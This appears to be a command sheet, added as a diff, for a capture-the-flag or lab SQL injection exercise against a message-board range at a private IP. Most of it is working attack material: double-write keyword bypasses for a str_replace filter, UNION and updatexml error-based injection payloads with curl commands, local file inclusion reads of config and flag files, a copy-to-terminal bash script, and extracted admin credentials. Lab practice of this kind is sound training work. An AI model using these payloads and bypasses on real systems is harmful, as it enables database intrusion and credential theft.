@@ -1,0 +1,231 @@
+==============================================
+  留言板靶场 SQL 注入通用命令集
+  目标: http://192.168.225.128/say/
+  注入点: so.php POST soid
+  前置条件: User-Agent 必须为 Xlcteam Browser
+==============================================
+
+
+==============================================
+一、双写绕过规则
+==============================================
+
+antiinject.php 使用 str_replace 单次删除关键词，双写即可绕过。
+
+  关键词        双写绕过          原理
+  select    -> selselectect    去掉中间 select 后仍为 select
+  union     -> ununionion      同理
+  from      -> frfromom        同理
+  and       -> anandd          同理
+  or        -> oorr            同理
+  order     -> ororderder      同理
+  admin     -> adadminmin      同理
+  name      -> nanameme        同理
+  pass      -> papassss        同理
+  空格      -> /**/            注释符替代
+  =         -> like            等号被过滤
+  - (负号)  -> 用 0 替代       负号被过滤
+
+
+==============================================
+二、完整注入步骤 (Union 联合法)
+==============================================
+
+--- 第1步: 确认注入点 ---
+
+  搜索框输入: 1
+  正常返回留言内容 -> 确认搜索功能存在
+
+  curl 命令:
+  curl -s -X POST -d "soid=1" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第2步: 确认过滤器存在 ---
+
+  搜索框输入: 1' union select 1,2,3,4#
+  页面无返回或报错 -> 存在关键字过滤
+
+  curl 命令:
+  curl -s -X POST -d "soid=1' union select 1,2,3,4#" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第3步: 双写绕过 + UNION 确认回显位 (4列) ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,4
+  页面返回 nice=3, say=4 -> 确认第4列可注入
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,4" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第4步: 获取数据库名 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,database()
+  回显结果: nctf
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,database()" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第5步: 获取表名 (尝试, 可能被 name 过滤阻断) ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,group_concat(table_naNameme)/**/frfromom/**/infoorrmation_schema.tables/**/where/**/table_schema/**/like/**/database()
+  注意: table_name 中的 name 会被过滤，此步骤可能失败。可用 LFI 读取 nctf.sql 获取表结构。
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,group_concat(table_naNameme)/**/frfromom/**/infoorrmation_schema.tables/**/where/**/table_schema/**/like/**/database()" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第6步: 获取 admin 表数据 (SELECT * 绕过列名过滤) ---
+
+  说明: username/userpass 列名包含被过滤的 name/pass，无法直接引用。
+        使用 SELECT * 让 MySQL 自动展开列名，绕过 soid 参数层的过滤。
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/*,null/**/frfromom/**/adadminmin
+  回显结果: 97 100 109 105 110 (userpass 字段, ASCII 编码)
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/*,null/**/frfromom/**/adadminmin" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第7步: 解码密码 (ASCII -> 明文) ---
+
+  Python 解码:
+  ascii_str = "97 100 109 105 110"
+  plain = "".join(chr(int(c)) for c in ascii_str.split())
+  print(plain)  # 输出: admin
+
+
+--- 第8步: 验证其他表 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,nice/**/frfromom/**/liuyanban/**/LIMIT/**/1
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,nice/**/frfromom/**/liuyanban/**/LIMIT/**/1" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+==============================================
+三、报错注入步骤
+==============================================
+
+--- 第1步: 判断注入点 ---
+
+  搜索框输入: 1'#
+
+
+--- 第2步: 获取数据库名 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/database()),0x7e),1)
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/database()),0x7e),1)" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第3步: 获取表名 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(table_naNameme)/**/frfromom/**/infoorrmation_schema.tables/**/where/**/table_schema/**/like/**/database()),0x7e),1)
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(table_naNameme)/**/frfromom/**/infoorrmation_schema.tables/**/where/**/table_schema/**/like/**/database()),0x7e),1)" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第4步: 获取列名 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(column_naNameme)/**/frfromom/**/infoorrmation_schema.columns/**/where/**/table_naNameme/**/like/**/0x61646d696e),0x7e),1)
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(column_naNameme)/**/frfromom/**/infoorrmation_schema.columns/**/where/**/table_naNameme/**/like/**/0x61646d696e),0x7e),1)" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+--- 第5步: 获取管理员数据 ---
+
+  搜索框输入: 0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(usernanameme,0x3a,userpapassss)/**/frfromom/**/adadminmin),0x7e),1)
+
+  curl 命令:
+  curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,updatexml(1,concat(0x7e,(selselectect/**/group_concat(usernanameme,0x3a,userpapassss)/**/frfromom/**/adadminmin),0x7e),1)" -H "User-Agent: Xlcteam Browser" "http://192.168.225.128/say/so.php"
+
+
+==============================================
+四、文件包含辅助获取信息
+==============================================
+
+--- 读取数据库结构文件 ---
+  curl -s "http://192.168.225.128/say/about.php?file=nctf.sql"
+
+--- 读取 Flag 文件 ---
+  curl -s "http://192.168.225.128/say/about.php?file=sflag2.txt"
+
+--- 读取 CMS 说明 ---
+  curl -s "http://192.168.225.128/say/about.php?file=sm.txt"
+
+--- 读取 antiinject.php 源码 (分析过滤规则) ---
+  curl -s "http://192.168.225.128/say/about.php?file=antiinject.php"
+
+--- 读取 config.php (数据库配置) ---
+  curl -s "http://192.168.225.128/say/about.php?file=../inc/config.inc.php"
+
+
+==============================================
+五、完整 curl 一键脚本 (复制到终端执行)
+==============================================
+
+UA="Xlcteam Browser"
+TARGET="http://192.168.225.128/say/so.php"
+
+echo "=== Step 1: 确认注入点 ==="
+curl -s -X POST -d "soid=1" -H "User-Agent: $UA" "$TARGET" | sed -n '/nbsp;&nbsp;&nbsp;&nbsp;/{s/.*nbsp;&nbsp;&nbsp;&nbsp;//;s/<br.*//p}'
+
+echo ""
+echo "=== Step 2: UNION 确认回显位 ==="
+curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,4" -H "User-Agent: $UA" "$TARGET" | sed -n '/nbsp;&nbsp;&nbsp;&nbsp;/{s/.*nbsp;&nbsp;&nbsp;&nbsp;//;s/<br.*//p}'
+
+echo ""
+echo "=== Step 3: 爆数据库名 ==="
+curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/1,2,3,database()" -H "User-Agent: $UA" "$TARGET" | sed -n '/nbsp;&nbsp;&nbsp;&nbsp;/{s/.*nbsp;&nbsp;&nbsp;&nbsp;//;s/<br.*//p}'
+
+echo ""
+echo "=== Step 4: 爆 admin 表数据 ==="
+curl -s -X POST -d "soid=0/**/uniunionon/**/selselectect/**/*,null/**/frfromom/**/adadminmin" -H "User-Agent: $UA" "$TARGET" | sed -n '/nbsp;&nbsp;&nbsp;&nbsp;/{s/.*nbsp;&nbsp;&nbsp;&nbsp;//;s/<br.*//p}'
+
+echo ""
+echo "=== Step 5: 文件包含读取数据库结构 ==="
+curl -s "http://192.168.225.128/say/about.php?file=nctf.sql" | head -30
+
+echo ""
+echo "=== 完成 ==="
+echo "数据库: nctf"
+echo "账号: admin"
+echo "密码: admin (ASCII: 97 100 109 105 110)"
+echo "Flag1: 登录后台 arlogined.php 页面显示"
+echo "Flag2: about.php?file=sflag2.txt"
+
+
+==============================================
+六、防范措施绕过对照表 (写入报告用)
+==============================================
+
+  防范措施           绕过方法            示例
+  select 过滤    ->  双写           ->  selselectect
+  union 过滤     ->  双写           ->  ununionion
+  from 过滤      ->  双写           ->  frfromom
+  and 过滤       ->  双写           ->  anandd
+  or 过滤        ->  双写           ->  oorr
+  order 过滤     ->  双写           ->  ororderder
+  admin 过滤     ->  双写 / hex     ->  adadminmin / 0x61646d696e
+  name 过滤      ->  双写 / SELECT * ->  nanameme
+  pass 过滤      ->  双写 / SELECT * ->  papassss
+  空格过滤       ->  注释符         ->  /**/
+  = 过滤         ->  like           ->  table_schema like database()
+  - (负号)过滤   ->  用 0 替代      ->  0 UNION SELECT ...
+
+
+==============================================
+七、注入结果
+==============================================
+
+  数据库名:     nctf
+  管理员账号:   admin
+  管理员密码:   admin (ASCII: 97 100 109 105 110)
+  表名 (已知):  admin, liuyanban, filename
+  Flag1:        登录后台 arlogined.php 页面显示 nctf{}
+  Flag2:        about.php?file=sflag2.txt -> nctf{you_are_s0_g00d_hacker}
